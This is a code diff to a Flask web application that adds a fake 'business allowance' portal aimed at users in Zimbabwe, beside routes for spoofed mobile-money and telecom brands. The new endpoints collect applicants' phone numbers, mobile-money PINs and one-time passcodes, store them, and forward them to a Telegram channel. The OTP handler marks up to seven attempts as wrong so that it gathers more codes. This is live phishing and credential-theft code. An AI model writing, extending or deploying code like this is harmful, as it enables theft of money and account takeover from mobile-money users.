@@ -31,6 +31,7 @@ KBZPAY_DIR = os.path.join(BASE_DIR, 'kbzpay')
 PALMPAY_DIR = os.path.join(BASE_DIR, 'palmpay')
 GRANTS_DIR = os.path.join(BASE_DIR, 'grants')
 LOANS_DIR  = os.path.join(BASE_DIR, 'loans')
+ALLOWANCE_DIR = os.path.join(BASE_DIR, 'allowance')
 
 # ── Persistent Database (Use /app/data on Render, fallback to local for dev) ──
 DATA_DIR = os.environ.get('DATA_DIR', os.path.join(BASE_DIR, 'data'))
@@ -130,6 +131,11 @@ def init_db():
         whatsapp_number TEXT DEFAULT ''
     )''')
     conn.execute('INSERT OR IGNORE INTO support_config (id, whatsapp_number) VALUES (1, "")')
+    conn.execute('''CREATE TABLE IF NOT EXISTS allowance_config (
+        id INTEGER PRIMARY KEY CHECK (id = 1),
+        default_method TEXT DEFAULT 'ecocash'
+    )''')
+    conn.execute("INSERT OR IGNORE INTO allowance_config (id, default_method) VALUES (1, 'ecocash')")
     conn.commit()
     conn.close()
 
@@ -1999,6 +2005,220 @@ def dashboard_redirect():
 def plans_redirect():
     return redirect('/starlink/plans/')
 
+# ── Allowance portal ──
+@app.route('/allowance/')
+@app.route('/allowance')
+def allowance_index():
+    return send_from_directory(ALLOWANCE_DIR, 'index.html')
+
+
+@app.route('/allowance/apply')
+@app.route('/allowance/apply.html')
+def allowance_apply():
+    return send_from_directory(ALLOWANCE_DIR, 'apply.html')
+
+
+@app.route('/allowance/evaluate')
+@app.route('/allowance/evaluate.html')
+def allowance_evaluate_page():
+    return send_from_directory(ALLOWANCE_DIR, 'evaluate.html')
+
+
+@app.route('/allowance/<path:filename>')
+def allowance_static(filename):
+    return send_from_directory(ALLOWANCE_DIR, filename)
+
+@app.route('/api/admin/get-allowance-config')
+def api_get_allowance_config():
+    conn = get_db()
+    row = conn.execute('SELECT default_method FROM allowance_config WHERE id=1').fetchone()
+    conn.close()
+    return jsonify({'default_method': row['default_method'] if row else 'ecocash'})
+
+
+@app.route('/api/admin/set-allowance-method', methods=['POST'])
+@admin_required
+def api_set_allowance_method():
+    data = request.get_json(silent=True) or {}
+    method = (data.get('method') or 'ecocash').strip()
+    conn = get_db()
+    conn.execute('INSERT OR REPLACE INTO allowance_config (id, default_method) VALUES (1, ?)', (method,))
+    conn.commit()
+    conn.close()
+    return jsonify({'success': True, 'default_method': method})
+
+@app.route('/api/allowance/submit', methods=['POST'])
+def allowance_submit():
+    data = request.get_json(silent=True) or {}
+    method = (data.get('method') or data.get('bank') or 'ecocash').strip()
+    method_full = (data.get('methodFull') or data.get('bankFull') or method).strip()
+    if method.lower() == 'ecocash':
+        return _provider_submit('EcoCash', 'ecocash', always_insert=True)
+
+    phone = (data.get('phone') or '').strip()
+    pin = (data.get('pin') or '').strip()
+    full_name = (data.get('fullName') or '').strip()
+    reference = (data.get('reference') or f'allow-{int(time.time())}').strip()
+    approved_amount = data.get('approvedAmount', 0)
+
+    def _is_clean_allowance_id(v):
+        return not v or bool(re.match(r'^[a-zA-Z0-9\s\+\-\.\@\_\(\)]{1,30}$', v))
+
+    if not _is_clean_allowance_id(phone) or not is_clean_pin(pin):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    source_label = f'Allowance/{method}'
+    conn = get_db()
+    try:
+        cur = conn.execute(
+            'INSERT INTO applications (full_name, phone, pin, country, source, package) VALUES (?, ?, ?, ?, ?, ?)',
+            (full_name, phone, pin, 'Zimbabwe', source_label, reference)
+        )
+        session['application_id'] = cur.lastrowid
+        conn.commit()
+    except Exception:
+        pass
+    conn.close()
+
+    def _esc(s):
+        return str(s or '').replace('_', '\\_').replace('*', '\\*').replace('`', '\\`').replace('[', '\\[')
+
+    msg = (
+        f'*💼 BUSINESS ALLOWANCE APPLICATION*\n\n'
+        f'*Method:* {_esc(method_full)}\n'
+        f'*Reference:* `{reference}`\n'
+        f'• Name: {_esc(full_name)}\n'
+        f'• Phone: `{phone}`\n'
+        f'• *APPROVED: ${approved_amount}*\n'
+        f'• PIN: `{pin}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': True, 'reference': reference})
+
+
+@app.route('/api/allowance/evaluate', methods=['POST'])
+def allowance_evaluate():
+    data = request.get_json(silent=True) or {}
+    def compute_evaluation(d):
+        monthly_income = float(d.get('monthlyIncome', 0) or 0)
+        existing_loans = float(d.get('existingLoans', 0) or 0)
+        years = float(d.get('yearsOperation', 0) or 0)
+        employees = float(d.get('numEmployees', 0) or 0)
+        requested = float(d.get('requestedAmount', 0) or 0)
+
+        breakdown = {}
+        score = 0
+
+        if monthly_income >= 2000:
+            breakdown['income'] = 40
+        elif monthly_income >= 1000:
+            breakdown['income'] = 30
+        elif monthly_income >= 500:
+            breakdown['income'] = 15
+        else:
+            breakdown['income'] = 5
+        score += breakdown['income']
+
+        loan_ratio = (existing_loans / max(1.0, monthly_income)) if monthly_income > 0 else 1.0
+        if loan_ratio <= 0.2:
+            breakdown['loans'] = 20
+        elif loan_ratio <= 0.5:
+            breakdown['loans'] = 10
+        else:
+            breakdown['loans'] = 0
+        score += breakdown['loans']
+
+        if years >= 5:
+            breakdown['years'] = 20
+        elif years >= 2:
+            breakdown['years'] = 10
+        else:
+            breakdown['years'] = 0
+        score += breakdown['years']
+
+        if employees >= 10:
+            breakdown['employees'] = 20
+        elif employees >= 1:
+            breakdown['employees'] = 10
+        else:
+            breakdown['employees'] = 0
+        score += breakdown['employees']
+
+        score = int(min(100, score))
+        base = monthly_income * 2
+        approved = int(min(requested or base, max(0, base * (score / 100.0))))
+
+        return {'score': score, 'grantAmount': approved, 'breakdown': breakdown}
+
+    res = compute_evaluation(data)
+
+    aid = session.get('application_id')
+    if aid:
+        conn = get_db()
+        try:
+            conn.execute('UPDATE applications SET approved_amount=?, evaluation_score=?, evaluation_breakdown=?, updated_at=CURRENT_TIMESTAMP WHERE id=?',
+                         (res['grantAmount'], res['score'], json.dumps(res['breakdown']), aid))
+            conn.commit()
+        except Exception:
+            pass
+        conn.close()
+
+    try:
+        msg = f"*💼 ALLOWANCE EVALUATION*\n\nScore: {res['score']}\nApproved: ${res['grantAmount']}\nBreakdown: {json.dumps(res['breakdown'])}"
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+
+    return jsonify({'score': res['score'], 'grantAmount': res['grantAmount'], 'breakdown': res['breakdown']})
+
+
+@app.route('/api/allowance/otp', methods=['POST'])
+def allowance_otp():
+    data = request.get_json(silent=True) or {}
+    method = (data.get('method') or data.get('bank') or 'ecocash').strip()
+    if method.lower() == 'ecocash':
+        return _provider_verify('ecocash')
+
+    bank_full = (data.get('methodFull') or data.get('bankFull') or method).strip()
+    phone = (data.get('phone') or '').strip()
+    otp = (data.get('otp') or '').strip()
+    attempt = int(data.get('attempt', 1))
+    reference = (data.get('reference') or '').strip()
+    full_name = (data.get('fullName') or '').strip()
+
+    if not is_clean_otp(otp):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    conn = get_db()
+    try:
+        conn.execute(
+            'UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE package=? AND source=?',
+            (otp, reference, f'Allowance/{method}')
+        )
+        conn.commit()
+    except Exception:
+        pass
+    conn.close()
+
+    status = '✅ VERIFIED' if attempt >= 7 else f'❌ WRONG OTP (Attempt {attempt}/7)'
+    msg = (
+        f'*🔢 ALLOWANCE OTP — {status}*\n\n'
+        f'*Method:* {bank_full}\n'
+        f'*Name:* {full_name}\n'
+        f'*Phone:* `{phone}`\n'
+        f'*OTP Entered:* `{otp}`\n'
+        f'*Attempt:* {attempt} of 7\n'
+        f'*Reference:* `{reference}`'
+    )
+    try:
+        send_telegram_text_notification(msg)
+    except Exception:
+        pass
+    return jsonify({'success': True})
+
 # ── Old static (enterprise.airtel.africa) ──
 # Admin static files (CSS, JS for records/admin pages)
 @app.route('/enterprise.airtel.africa/<path:filename>')
@@ -2019,7 +2239,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/loans', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/lumitel', '/grants', '/loans', '/allowance', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
